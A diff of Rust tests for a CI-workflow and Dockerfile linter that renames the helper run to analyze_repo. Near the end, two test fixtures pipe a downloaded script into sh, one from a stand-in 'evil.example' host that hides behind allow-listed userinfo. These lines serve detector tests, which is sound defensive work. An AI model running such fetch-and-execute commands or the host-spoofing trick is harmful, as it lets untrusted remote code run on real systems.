@@ -7,7 +7,7 @@ mod support;
 use gob_rules::{Finding, Severity, UnresolvedReason};
 use gob_text::FileInterner;
 use grimble_ci::{CiConfig, CiInput, Verdict, analyze};
-use support::{config_of, extras, run};
+use support::{analyze_repo, config_of, extras};
 
 /// Run one example and keep the findings of the page's rule.
 fn runner(case: &gob_mdtest::Case) -> Vec<Finding> {
@@ -38,7 +38,7 @@ fn runner(case: &gob_mdtest::Case) -> Vec<Finding> {
     let mut repo: Vec<(&str, &str)> = vec![(case.file_name.as_str(), case.text.as_str())];
     repo.extend(extra.iter().map(|(p, t)| (*p, t.as_str())));
     let mut files = FileInterner::new();
-    run(&repo, &config)
+    analyze_repo(&repo, &config)
         .findings
         .into_iter()
         .filter(|f| f.rule == case.rule.as_str())
@@ -53,7 +53,7 @@ const BARE: &str = "name: ci\non: push\njobs:\n  build:\n    runs-on: ubuntu-lat
 #[test]
 fn missing_permissions_and_timeout_fire_with_the_remedy() {
     // frob:tests crates/grimble-ci/src/lib.rs::analyze
-    let report = run(&[(".github/workflows/ci.yml", BARE)], &CiConfig::default());
+    let report = analyze_repo(&[(".github/workflows/ci.yml", BARE)], &CiConfig::default());
     let of = |id: &str| {
         report
             .findings
@@ -79,7 +79,7 @@ fn ci004_flags_a_push_workflow_without_concurrency_and_ci011_a_privileged_pull_r
     // frob:tests crates/grimble-ci/src/rules/ci004.rs::Ci004
     // frob:tests crates/grimble-ci/src/rules/ci011.rs::Ci011
     let ids = |text: &str| -> Vec<String> {
-        run(&[(".github/workflows/ci.yml", text)], &CiConfig::default())
+        analyze_repo(&[(".github/workflows/ci.yml", text)], &CiConfig::default())
             .findings
             .into_iter()
             .map(|f| f.rule.to_string())
@@ -106,7 +106,7 @@ fn ci004_flags_a_push_workflow_without_concurrency_and_ci011_a_privileged_pull_r
 #[test]
 fn no_files_makes_every_rule_not_applicable() {
     // frob:tests crates/grimble-ci/src/lib.rs::analyze
-    let report = run(&[("README.md", "hi")], &CiConfig::default());
+    let report = analyze_repo(&[("README.md", "hi")], &CiConfig::default());
     assert!(report.findings.is_empty());
     assert_eq!(report.not_applicable.len(), 21);
 }
@@ -114,7 +114,7 @@ fn no_files_makes_every_rule_not_applicable() {
 #[test]
 fn unparsable_workflow_is_unresolved() {
     // frob:tests crates/grimble-ci/src/lib.rs::analyze
-    let report = run(
+    let report = analyze_repo(
         &[(".github/workflows/ci.yml", "on: [\n  :")],
         &CiConfig::default(),
     );
@@ -125,7 +125,7 @@ fn unparsable_workflow_is_unresolved() {
 
 /// Rule ids of every finding in a one-file run.
 fn ids(body: &str, cfg: &CiConfig) -> Vec<String> {
-    run(&[(".github/workflows/ci.yml", body)], cfg)
+    analyze_repo(&[(".github/workflows/ci.yml", body)], cfg)
         .findings
         .iter()
         .map(|f| f.rule.to_owned())
@@ -199,7 +199,7 @@ fn host_binds_and_converts() {
     // frob:tests crates/grimble-verdict/src/lib.rs::Verdict.into_finding
     assert_eq!(grimble_ci::rules::bind::<Fixed>().len(), 21);
     assert_eq!(grimble_ci::host::CiHost::ci_subjects_of(&Fixed, "CI002"), 5);
-    let report = run(&[(".github/workflows/ci.yml", BARE)], &CiConfig::default());
+    let report = analyze_repo(&[(".github/workflows/ci.yml", BARE)], &CiConfig::default());
     let mut files = FileInterner::new();
     let converted: Vec<_> = report
         .findings
@@ -227,7 +227,7 @@ fn bad_verbs(script: &str, extra_step_keys: &str) -> Vec<String> {
     let wf = verb_workflow(script, extra_step_keys);
     let dependabot =
         "version: 2\nupdates:\n  - package-ecosystem: github-actions\n    directory: /\n";
-    run(
+    analyze_repo(
         &[
             (".github/workflows/ci.yml", wf.as_str()),
             (".github/dependabot.yml", dependabot),
@@ -249,7 +249,7 @@ fn unknown_frob_verb_fires() {
         bad_verbs("frob ticket frobnicate T-1\n", ""),
         ["ticket frobnicate"]
     );
-    let found = run(
+    let found = analyze_repo(
         &[(
             ".github/workflows/ci.yml",
             verb_workflow("frob frobnicate\n", "").as_str(),
@@ -470,7 +470,7 @@ fn ci016_on(script: &str) -> Vec<Severity> {
     );
     let text =
         format!("name: ci\non: pull_request_target\npermissions:\n  contents: read\njobs:\n{job}");
-    run(
+    analyze_repo(
         &[(".github/workflows/ci.yml", text.as_str())],
         &CiConfig::default(),
     )
@@ -605,7 +605,7 @@ fn unreadable_and_unparsable_inputs_are_unresolved_not_skipped() {
         assert!(unresolved(rule), "{rule}");
     }
     // A parse failure is not filed under CI002, which a repository may except or turn off.
-    let broken = run(
+    let broken = analyze_repo(
         &[(".github/workflows/ci.yml", "on: [\n  :")],
         &CiConfig::default(),
     );
@@ -813,7 +813,7 @@ fn ci012_a_rustup_install_flag_is_not_the_toolchain() {
         (".github/dependabot.yml", dependabot),
         ("rust-toolchain.toml", "[toolchain]\nchannel = \"1.90\"\n"),
     ];
-    let report = run(&files, &CiConfig::default());
+    let report = analyze_repo(&files, &CiConfig::default());
     assert!(
         report
             .findings
@@ -857,7 +857,7 @@ jobs:
 {}",
         job(".inf")
     );
-    let bare = run(
+    let bare = analyze_repo(
         &[(".github/workflows/ci.yml", bare.as_str())],
         &CiConfig::default(),
     );
@@ -874,7 +874,7 @@ fn duplicate_workflow_keys_do_not_parse() {
     // frob:tests crates/grimble-ci/src/yaml.rs::from_str
     let dup =
         "on: push\non: pull_request\njobs:\n  a:\n    runs-on: x\n    steps:\n      - run: echo\n";
-    let report = run(&[(".github/workflows/ci.yml", dup)], &CiConfig::default());
+    let report = analyze_repo(&[(".github/workflows/ci.yml", dup)], &CiConfig::default());
     assert!(
         report
             .findings
@@ -887,7 +887,7 @@ fn duplicate_workflow_keys_do_not_parse() {
 
 /// The findings of `rule` for a repository holding only this `Dockerfile`.
 fn dk(rule: &str, text: &str) -> Vec<Verdict> {
-    run(&[("Dockerfile", text)], &CiConfig::default())
+    analyze_repo(&[("Dockerfile", text)], &CiConfig::default())
         .findings
         .into_iter()
         .filter(|f| f.rule == rule)
@@ -1047,7 +1047,7 @@ fn dk003_and_dk002_are_unresolved_for_an_arg_image_with_no_default() {
         require_digest: true,
         ..CiConfig::default()
     };
-    let strict: Vec<_> = run(&[("Dockerfile", unknown)], &cfg)
+    let strict: Vec<_> = analyze_repo(&[("Dockerfile", unknown)], &cfg)
         .findings
         .into_iter()
         .filter(|f| f.rule == "DK002")
@@ -1061,7 +1061,7 @@ fn dk003_and_dk002_are_unresolved_for_an_arg_image_with_no_default() {
 fn ci005_is_unresolved_for_an_expression_timeout() {
     // frob:tests crates/grimble-ci/src/ci.rs::timeouts
     let wf = "name: x\non: push\njobs:\n  c:\n    runs-on: ubuntu-latest\n    timeout-minutes: ${{ inputs.t }}\n    steps:\n      - run: echo hi\n";
-    let report = run(&[(".github/workflows/ci.yml", wf)], &CiConfig::default());
+    let report = analyze_repo(&[(".github/workflows/ci.yml", wf)], &CiConfig::default());
     let found: Vec<_> = report
         .findings
         .iter()
@@ -1083,7 +1083,7 @@ fn ci012_reads_a_later_rustup_line_and_skips_tooling_directories() {
         ("rust-toolchain.toml", "[toolchain]\nchannel = \"1.90\"\n"),
     ];
     let anchored = |repo: &[(&str, &str)], what: &str| {
-        run(repo, &CiConfig::default())
+        analyze_repo(repo, &CiConfig::default())
             .findings
             .iter()
             .any(|f| f.rule == "CI012" && f.anchor.contains(what))
@@ -1121,7 +1121,7 @@ fn ci017_judges_pin_comments_and_cross_workflow_conflicts() {
     };
     let hits = |files: &[(&str, String)]| {
         let repo: Vec<(&str, &str)> = files.iter().map(|(p, t)| (*p, t.as_str())).collect();
-        run(&repo, &CiConfig::default())
+        analyze_repo(&repo, &CiConfig::default())
             .findings
             .iter()
             .filter(|f| f.rule == "CI017")
@@ -1154,7 +1154,7 @@ fn ci017_gives_each_uncommented_pin_of_one_action_its_own_anchor() {
         step.repeat(3)
     );
     let repo = [(".github/workflows/a.yml", text.as_str())];
-    let report = run(&repo, &CiConfig::default());
+    let report = analyze_repo(&repo, &CiConfig::default());
     let mut anchors: Vec<&str> = report
         .findings
         .iter()
@@ -1196,7 +1196,7 @@ fn ci017_accepts_a_workflow_with_thousands_of_pins() {
     // frob:tests crates/grimble-ci/src/lib.rs::analyze
     let text = workflow_with_pins(4000);
     let repo = [(".github/workflows/a.yml", text.as_str())];
-    let report = run(&repo, &CiConfig::default());
+    let report = analyze_repo(&repo, &CiConfig::default());
     assert!(report.findings.iter().all(|f| f.rule != "CI017"));
 }
 
@@ -1206,7 +1206,7 @@ fn dk004_allow_list_reads_the_host_after_any_userinfo() {
     let mut config = CiConfig::default();
     config.allow_pipe_hosts.push("trusted.example".to_owned());
     let text = "FROM alpine:3.20\nRUN curl -fsSL https://trusted.example:x@evil.example/i.sh | sh\nUSER app\n";
-    let report = run(&[("Dockerfile", text)], &config);
+    let report = analyze_repo(&[("Dockerfile", text)], &config);
     let hits = report.findings.iter().filter(|f| f.rule == "DK004").count();
     assert_eq!(hits, 1);
 }
@@ -1218,7 +1218,7 @@ fn dk004_allow_list_still_admits_the_allowed_host_in_any_case() {
     config.allow_pipe_hosts.push("trusted.example".to_owned());
     let text =
         "FROM alpine:3.20\nRUN curl -fsSL https://Trusted.Example:8443/i.sh | sh\nUSER app\n";
-    let report = run(&[("Dockerfile", text)], &config);
+    let report = analyze_repo(&[("Dockerfile", text)], &config);
     let hits = report.findings.iter().filter(|f| f.rule == "DK004").count();
     assert_eq!(hits, 0);
 }
